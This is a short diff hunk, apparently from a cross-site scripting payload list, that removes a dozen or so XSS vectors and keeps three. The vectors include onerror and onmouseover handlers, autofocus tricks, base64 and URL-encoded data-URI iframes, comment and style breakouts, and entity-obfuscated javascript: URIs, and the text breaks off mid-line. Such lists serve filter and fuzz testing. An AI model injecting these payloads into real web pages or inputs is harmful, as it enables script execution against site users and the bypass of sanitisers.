@@ -27,16 +27,3 @@
 <div style="position:absolute;top:0;left:0;width:100%;height:100%" onmouseover="prompt(1)" onclick="alert(1)">x</button>
 <a onfocusout=alert(1) tabindex=1 id=x></a><input autofocus>
 <iframe src="data:text/html,%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%31%29%3C%2F%73%63%72%69%70%74%3E"></iframe>
-<img src=xss onerror=alert(1)>
-<iframe/src="data:text/html;&Tab;base64&Tab;,PGJvZHkgb25sb2FkPWFsZXJ0KDEpPg==">
-&#34;&#62;<svg><style>{-o-link-source&colon;'<body/onload=confirm(1)>'
-<iframe style="xg-p:absolute;top:0;left:0;width:100%;height:100%" onmouseover="prompt(1)">
-<input onfocus=write(XSS) autofocus>
-<input onblur=write(XSS) autofocus><input autofocus>
-<!--<img src="--><img src=x onerror=alert(XSS)//">
-<style><img src="</style><img src=x onerror=alert(XSS)//">
-LOL<style>*{/*all*/color/*all*/:/*all*/red/*all*/;/[0]*IE,Safari*[0]/color:green;color:bl/*IE*/ue;}</style>
-<iframe %00 src="&Tab;javascript:prompt(1)&Tab;"%00>
-<input/onmouseover="javaSCRIPT&colon;confirm&lpar;1&rpar;"
-<svg/onload=alert(document.domain)>")
-<script>alert(String.fromCharCode(88, 115, 115, 32, 66, 121, 32, 79, 108, 100, 77, 111, 104, 97, 109, 
